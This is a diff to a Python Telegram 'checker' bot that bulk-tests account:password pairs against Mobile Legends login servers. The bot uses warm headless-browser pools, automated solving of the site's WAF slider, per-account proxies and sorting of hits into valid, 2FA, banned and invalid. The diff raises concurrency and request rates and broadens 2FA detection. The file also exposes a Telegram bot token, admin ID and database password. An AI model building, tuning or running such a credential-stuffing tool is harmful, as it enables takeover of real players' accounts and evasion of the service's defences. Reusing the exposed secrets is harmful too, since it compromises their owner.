@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
-import os, re, io, sys, json, time, logging, threading, random, string, datetime
+import os, re, io, sys, json, time, logging, threading, random, string, datetime, sqlite3
 import asyncio, hashlib, uuid, math, queue
 from dataclasses import dataclass, field
 from concurrent.futures import ThreadPoolExecutor
@@ -8,7 +8,6 @@ from collections import deque as _deque
 from urllib.parse import urlparse
 import requests
 from PIL import Image, ImageDraw, ImageFont, ImageFilter
-import pg8000.dbapi as pg
 
 for _stream in (sys.stdout, sys.stderr):
     try: _stream.reconfigure(encoding='utf-8', errors='backslashreplace')
@@ -26,28 +25,20 @@ BOT_TOKEN    = "8928614424:AAGLn6ICGBsLWaTGhP_xkukJrMBQb5xxTUI"
 ADMIN_ID     = 8621676055
 ALLOWED_GROUP_ID = "@etoshim"
 
-DB_CONFIG = {
-    "user": "u0_a239",
-    "password": "postgres",
-    "host": "127.0.0.1",
-    "port": 5432,
-    "database": "mlbb_bot"
-}
-
-# Browser-engine config (from bindserver.py)
-WARM_SIZE           = int(os.environ.get('WAF_WARM_PAGES', '4'))
+# Browser-engine config
+WARM_SIZE           = int(os.environ.get('WAF_WARM_PAGES', '8'))     # Increased for speed
 WARM_REBUILD_USE    = int(os.environ.get('WAF_WARM_REBUILD', '20'))
-WAF_FETCH_TIMEOUT_S = int(os.environ.get('WAF_SOLVE_TIMEOUT', '45'))
+WAF_FETCH_TIMEOUT_S = int(os.environ.get('WAF_SOLVE_TIMEOUT', '40'))
 FETCH_TIMEOUT_MS    = int(os.environ.get('WAF_FETCH_TIMEOUT_MS', '30000'))
-POLL_INTERVAL_S     = float(os.environ.get('WAF_POLL_INTERVAL', '0.08'))
-TIMEOUT_WATCHDOG    = int(os.environ.get('WAF_TIMEOUT_WATCHDOG', '6'))
+POLL_INTERVAL_S     = float(os.environ.get('WAF_POLL_INTERVAL', '0.05'))
+TIMEOUT_WATCHDOG    = int(os.environ.get('WAF_TIMEOUT_WATCHDOG', '8'))
 WATCHDOG_COOLDOWN   = float(os.environ.get('WAF_WATCHDOG_COOLDOWN', '30'))
-DEAD_BATCH_THRESHOLD= int(os.environ.get('WAF_DEAD_BATCH', '40'))
+DEAD_BATCH_THRESHOLD= int(os.environ.get('WAF_DEAD_BATCH', '100'))   # Increased to avoid false resets
 DEAD_BATCH_WINDOW   = float(os.environ.get('WAF_DEAD_BATCH_WINDOW', '180'))
 
-# Bot concurrency — browser ops are heavy, keep matched to warm pool
-CONCURRENCY  = max(2, WARM_SIZE)
-RPS          = 20.0        # effectively unlimited; throttled by warm pool
+# Bot concurrency
+CONCURRENCY  = max(10, WARM_SIZE)
+RPS          = 50.0
 LOGIN_TIMEOUT= WAF_FETCH_TIMEOUT_S + 60
 
 API          = f"https://api.telegram.org/bot{BOT_TOKEN}"
@@ -56,54 +47,42 @@ FILE_API     = f"https://api.telegram.org/file/bot{BOT_TOKEN}"
 LOG = logging.getLogger("checkerbot")
 logging.basicConfig(level=logging.INFO, format="%(asctime)s %(levelname)s: %(message)s")
 
-# ───────────────────────────── DATABASE SETUP ─────────────────────────────
-def get_db():
-    return pg.connect(
-        user=DB_CONFIG['user'], password=DB_CONFIG['password'],
-        host=DB_CONFIG['host'], port=DB_CONFIG['port'], database=DB_CONFIG['database']
-    )
+# ───────────────────────────── DATABASE (SQLITE LOCAL) ─────────────────────────────
+DB_FILE = "bot_data.db"
+_db_lock = threading.Lock()
 
 def init_db():
     try:
-        conn = get_db()
-        cur = conn.cursor()
-        cur.execute("""
-            CREATE TABLE IF NOT EXISTS users (
-                uid BIGINT PRIMARY KEY,
-                username TEXT,
-                vip_expires TIMESTAMP
-            )
-        """)
-        conn.commit(); cur.close(); conn.close()
-        LOG.info("Database initialized successfully.")
+        with sqlite3.connect(DB_FILE) as conn:
+            c = conn.cursor()
+            c.execute("""CREATE TABLE IF NOT EXISTS users (
+                uid INTEGER PRIMARY KEY, username TEXT, vip_expires REAL
+            )""")
+            conn.commit()
+        LOG.info("SQLite Database initialized successfully.")
     except Exception as e:
-        LOG.error(f"Database connection failed: {e}")
+        LOG.error(f"DB Init Error: {e}")
 
 def db_get_vip(uid):
     try:
-        conn = get_db(); cur = conn.cursor()
-        cur.execute("SELECT vip_expires FROM users WHERE uid = %s", (uid,))
-        row = cur.fetchone()
-        cur.close(); conn.close()
-        if row and row[0]:
-            if isinstance(row[0], datetime.datetime): return row[0].timestamp()
-            return float(row[0])
-    except Exception as e:
-        LOG.error(f"DB Get VIP Error: {e}")
+        with _db_lock, sqlite3.connect(DB_FILE) as conn:
+            c = conn.cursor()
+            c.execute("SELECT vip_expires FROM users WHERE uid = ?", (uid,))
+            row = c.fetchone()
+            if row and row[0]: return float(row[0])
+    except Exception: pass
     return 0
 
 def db_set_vip(uid, hours, username=""):
     try:
-        conn = get_db(); cur = conn.cursor()
         expire_time = time.time() + (hours * 3600)
-        dt = datetime.datetime.fromtimestamp(expire_time)
-        cur.execute("""
-            INSERT INTO users (uid, username, vip_expires)
-            VALUES (%s, %s, %s)
-            ON CONFLICT (uid) DO UPDATE
-            SET vip_expires = %s, username = %s
-        """, (uid, username, dt, dt, username))
-        conn.commit(); cur.close(); conn.close()
+        with _db_lock, sqlite3.connect(DB_FILE) as conn:
+            c = conn.cursor()
+            c.execute("""
+                INSERT INTO users (uid, username, vip_expires) VALUES (?, ?, ?)
+                ON CONFLICT (uid) DO UPDATE SET vip_expires = ?, username = ?
+            """, (uid, username, expire_time, expire_time, username))
+            conn.commit()
         return True
     except Exception as e:
         LOG.error(f"DB Save VIP Error: {e}")
@@ -111,14 +90,14 @@ def db_set_vip(uid, hours, username=""):
 
 def db_update_user(uid, username):
     try:
-        conn = get_db(); cur = conn.cursor()
-        cur.execute("""
-            INSERT INTO users (uid, username) VALUES (%s, %s)
-            ON CONFLICT (uid) DO UPDATE SET username = %s
-        """, (uid, username, username))
-        conn.commit(); cur.close(); conn.close()
-    except Exception:
-        pass
+        with _db_lock, sqlite3.connect(DB_FILE) as conn:
+            c = conn.cursor()
+            c.execute("""
+                INSERT INTO users (uid, username) VALUES (?, ?)
+                ON CONFLICT (uid) DO UPDATE SET username = ?
+            """, (uid, username, username))
+            conn.commit()
+    except Exception: pass
 
 init_db()
 
@@ -202,12 +181,21 @@ def send_doc(chat_id, filename, data: bytes, caption=None):
         LOG.warning("send_doc: %s", e)
         return {"ok": False}
 
-# ───────────────────────────── IMAGE GEN ─────────────────────────────
+# ───────────────────────────── IMAGE GEN (FIXED) ─────────────────────────────
 def get_font(size):
-    try: return ImageFont.truetype("/system/fonts/DroidSans.ttf", size)
-    except:
-        try: return ImageFont.truetype("arial.ttf", size)
-        except: return ImageFont.load_default()
+    # Comprehensive list of standard Android/Termux/Linux font paths
+    paths = [
+        "/system/fonts/Roboto-Regular.ttf",
+        "/system/fonts/DroidSans.ttf",
+        "/data/data/com.termux/files/usr/share/fonts/TTF/DejaVuSans.ttf",
+        "/usr/share/fonts/truetype/dejavu/DejaVuSans.ttf",
+        "arial.ttf"
+    ]
+    for p in paths:
+        if os.path.exists(p):
+            try: return ImageFont.truetype(p, size)
+            except Exception: pass
+    return ImageFont.load_default()
 
 def gen_math_image(text):
     W, H = 600, 150
@@ -220,35 +208,54 @@ def gen_math_image(text):
     bbox = draw.textbbox((0, 0), text, font=font)
     tw, th = bbox[2] - bbox[0], bbox[3] - bbox[1]
     x, y = (W - tw) // 2, (H - th) // 2 - 5
+    
+    # Draw text with a cyan glow
     draw.text((x-2, y-2), text, font=font, fill=(0, 255, 255))
     draw.text((x, y), text, font=font, fill=(255, 255, 255))
+    
     buf = io.BytesIO(); img.save(buf, format="PNG"); buf.seek(0)
     return buf
 
 def gen_captcha_image(text):
     W, H = 320, 120
-    bg = (random.randint(180, 255), random.randint(180, 255), random.randint(180, 255))
+    bg = (random.randint(200, 240), random.randint(200, 240), random.randint(200, 240))
     img = Image.new("RGB", (W, H), bg)
     draw = ImageDraw.Draw(img)
-    font = get_font(45)
+    font = get_font(50)
+    
+    # Draw each character with random rotation and position
     for i, char in enumerate(text):
-        char_img = Image.new("RGBA", (60, 60), (0, 0, 0, 0))
+        # Create a small canvas for the character to rotate it
+        char_img = Image.new("RGBA", (80, 80), (0, 0, 0, 0))
         char_draw = ImageDraw.Draw(char_img)
-        color = (random.randint(0, 80), random.randint(0, 80), random.randint(0, 80))
-        char_draw.text((10, 5), char, font=font, fill=color)
-        char_img = char_img.rotate(random.randint(-35, 35), expand=1, resample=Image.BICUBIC)
-        img.paste(char_img, (15 + i*55, 25), char_img)
-    for _ in range(8):
+        color = (random.randint(0, 100), random.randint(0, 100), random.randint(0, 100))
+        
+        # Draw char in the center of the small canvas
+        c_bbox = char_draw.textbbox((0, 0), char, font=font)
+        cw, ch = c_bbox[2] - c_bbox[0], c_bbox[3] - c_bbox[1]
+        char_draw.text(((80-cw)//2, (80-ch)//2 - 5), char, font=font, fill=color)
+        
+        # Rotate
+        char_img = char_img.rotate(random.randint(-30, 30), expand=1, resample=Image.BICUBIC)
+        
+        # Paste onto main image
+        img.paste(char_img, (10 + i*60, 15), char_img)
+
+    # Add noise lines
+    for _ in range(10):
         draw.line((random.randint(0, W), random.randint(0, H), random.randint(0, W), random.randint(0, H)),
-                  fill=(random.randint(0, 120),)*3, width=2)
-    for _ in range(600):
+                  fill=(random.randint(0, 150), random.randint(0, 150), random.randint(0, 150)), width=2)
+                  
+    # Add noise dots
+    for _ in range(500):
         draw.point((random.randint(0, W), random.randint(0, H)), fill=(0, 0, 0))
+
     img = img.filter(ImageFilter.SMOOTH)
     buf = io.BytesIO(); img.save(buf, format="PNG"); buf.seek(0)
     return buf
 
 # ═══════════════════════════════════════════════════════════════════════
-#  BROWSER ENGINE (ported from bindserver.py)
+#  BROWSER ENGINE
 # ═══════════════════════════════════════════════════════════════════════
 LOGIN_URL  = 'https://accountmtapi.mobilelegends.com'
 LOGIN_PAGE = 'https://mtacc.mobilelegends.com/v3.0/inapp/loginbyemail'
@@ -280,8 +287,7 @@ FETCH_HEADERS = {
 }
 
 def _waf_sign(op, p):
-    p = dict(p)
-    p["country"] = ""
+    p = dict(p); p["country"] = ""
     l = "".join(f"{k}={p[k]}&" for k in sorted(p) if p[k] is not None and k not in ("only_check", "sms_type"))
     return hashlib.md5((l + f"op={op}").encode()).hexdigest()
 
@@ -305,7 +311,6 @@ def _classify(t):
     if "<html" in low or "<!doctype" in low: return "HTML"
     return "LAIN"
 
-# ── Proxy helpers (bot passes a specific proxy per account) ──
 def _norm_proxy(p):
     if not p: return None
     return p if p.startswith(("http://", "https://", "socks5://")) else f"http://{p}"
@@ -319,10 +324,8 @@ def _get_playwright_proxy(req_proxies=None):
         if u.username: cfg["username"] = u.username
         if u.password: cfg["password"] = u.password
         return cfg
-    except Exception:
-        return None
+    except Exception: return None
 
-# ── Watchdog state ──
 _consecutive_timeouts = 0
 _timeout_lock = threading.Lock()
 _last_watchdog_reset = 0.0
@@ -366,7 +369,6 @@ def _record_login_verdict(kind):
     print(f"  \033[91m* DEAD BATCH: {streak} INVALID in {span:.0f}s\033[0m", flush=True)
     _watchdog_reset_pool()
 
-# ── Asyncio loop for browser ──
 _waf_browser      = None
 _waf_browser_lock = threading.Lock()
 _waf_loop         = None
@@ -488,7 +490,6 @@ def _spawn_rearm(ctx, page, wid, uses, req_proxies=None):
     asyncio.ensure_future(_rearm(ctx, page, wid, uses, req_proxies))
 
 def _watchdog_reset_pool():
-    """Drain warm queue and force fresh pages."""
     global _warm_queue, _warm_init
     loop = _ensure_waf_loop()
     async def _reset():
@@ -503,14 +504,12 @@ def _watchdog_reset_pool():
                 except Exception: break
         _warm_queue = None
         _warm_init = None
-        try:
-            await _init_warm_pool()
+        try: await _init_warm_pool()
         except Exception as e:
             print(f"  \033[91m* watchdog reset pool err: {e}\033[0m", flush=True)
     try: asyncio.run_coroutine_threadsafe(_reset(), loop)
     except Exception: pass
 
-# ── Slider solver ──
 async def _collect_cookies(ctx):
     cookies = {}
     try:
@@ -621,7 +620,6 @@ async def _solve_waf_in_page(page, ctx, wid=0):
     except Exception: pass
     return solved, reason
 
-# ── Fetch/abort JS helpers ──
 def _abortable_fetch_js(body, var_name="__loginPromise", abort_var="__loginAbort", timeout_ms=None):
     if timeout_ms is None: timeout_ms = FETCH_TIMEOUT_MS
     return (
@@ -689,7 +687,6 @@ async def _poll_login_attempt(page, ctx, wid, promise_var, abort_var, attempt_id
         await asyncio.sleep(POLL_INTERVAL_S)
     return None, solved, "poll_timeout"
 
-# ── Browser login (single-account, self-contained) ──
 async def _async_browser_login(account, password, req_proxies=None):
     if not _HAS_BROWSER: return None, "browser_not_available"
     try:
@@ -752,7 +749,6 @@ def _browser_login(account, password, req_proxies=None):
     try: return fut.result(timeout=LOGIN_TIMEOUT)
     except Exception as e: return None, f"timeout_or_error:{e}"
 
-# ── Backend facade (unchanged signature — everything downstream stays the same) ──
 class Backend:
     def login(self, acct, pwd, proxy=None):
         req_proxies = [proxy] if proxy else None
@@ -778,7 +774,7 @@ def parse_proxies(text):
     return proxies
 
 # ═══════════════════════════════════════════════════════════════════════
-#  CLASSIFY & PARSING
+#  CLASSIFY & PARSING (FIXED 2FA DETECTION)
 # ═══════════════════════════════════════════════════════════════════════
 _ACCT_RE = re.compile(r"^([^:|\s]+)[:|](.+)$")
 
@@ -800,7 +796,11 @@ def _classify_raw_body(raw):
                 return ("valid", raw[:150], extra)
         except ValueError: pass
     low = raw.lower()
-    if "2fa" in low or "verification" in low or "verify" in low: return ("2fa", raw[:150], extra)
+    
+    # Catch 2FA strings aggressively
+    if any(k in low for k in ("2fa", "verification", "verify", "email code", "auth code", "mfa", "authenticator")):
+        return ("2fa", raw[:150], extra)
+        
     if "ban" in low: return ("ban", raw[:150], extra)
     if any(k in low for k in ("success", "logged in", "welcome")): return ("valid", raw[:150], extra)
     if any(k in low for k in ("invalid", "incorrect", "wrong password", "failed",
@@ -827,6 +827,10 @@ _INVALID_KEYWORDS = (
     "user does not exist", "no such user", "bad credentials",
 )
 _SUCCESS_KEYWORDS = ("success", "logged in", "login ok", "welcome", "authenticated")
+_2FA_KEYWORDS = (
+    "2fa", "verification", "verify", "email code", "auth code", 
+    "mfa", "authenticator", "email_code", "verification_code"
+)
 
 def classify(status_code, body):
     if not body: return ("error", "empty response", {})
@@ -884,14 +888,18 @@ def classify(status_code, body):
         elif isinstance(level_val, (int, float)) and level_val > 0: has_player_data = True
 
     combined_low = f"{msg} {status_field} {success_field}".lower()
-    has_invalid_kw = any(k in combined_low for k in _INVALID_KEYWORDS)
-    has_success_kw = any(k in combined_low for k in _SUCCESS_KEYWORDS)
-
-    if "2fa" in combined_low or "verification" in combined_low or "verify" in combined_low \
-       or code in (1009, 1010): return ("2fa", "2FA Required", extra)
+    
+    # 1. Aggressive 2FA Detection (Must be checked BEFORE invalid/error)
+    if any(k in combined_low for k in _2FA_KEYWORDS) or code in (1009, 1010):
+        return ("2fa", f"2FA Required ({msg})", extra)
+        
     if "ban" in combined_low or r.get("ban_reason") or j.get("ban_reason"):
         reason = r.get("ban_reason") or j.get("ban_reason")
         return ("ban", f"Reason: {reason}", extra)
+        
+    has_invalid_kw = any(k in combined_low for k in _INVALID_KEYWORDS)
+    has_success_kw = any(k in combined_low for k in _SUCCESS_KEYWORDS)
+    
     if has_invalid_kw: return ("invalid", msg or "invalid credentials", extra)
     if status_field in ("fail", "failed", "error", "false", 0, "0", False) \
        and not isinstance(status_field, bool):
@@ -1336,7 +1344,6 @@ def main():
     _bot_username = me['result']['username']
     print(f"Bot @{_bot_username} running.")
 
-    # Pre-warm browser engine
     if _HAS_BROWSER:
         try:
             _ensure_waf_loop()
